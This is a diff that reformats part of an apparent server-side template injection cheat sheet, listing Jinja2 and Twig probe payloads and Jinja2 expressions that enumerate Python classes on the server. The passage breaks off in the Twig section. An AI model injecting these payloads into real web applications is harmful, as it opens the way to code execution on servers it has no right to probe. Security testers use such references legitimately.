@@ -1,28 +1,32 @@
-# Jinja 2 
+## Jinja 2
+
 Characteristic payload
+
 ```
 {{'7' * 7}}
 ```
+
 Renders as:
 
 ```
 7777777
 ```
 
-### Extract classes from the server.
+### Extract classes from the server
 
 ```
 {{ [].class.base.subclasses() }} # get all classes
 {{''.class.mro()[1].subclasses()}}
 ```
--------------------------------------------------------------------
 
-# Twig 
+## Twig 
 
 Characteristic payload
+
 ```
 {{'7' * 7}}
 ```
+
 Renders as:
 
 ```
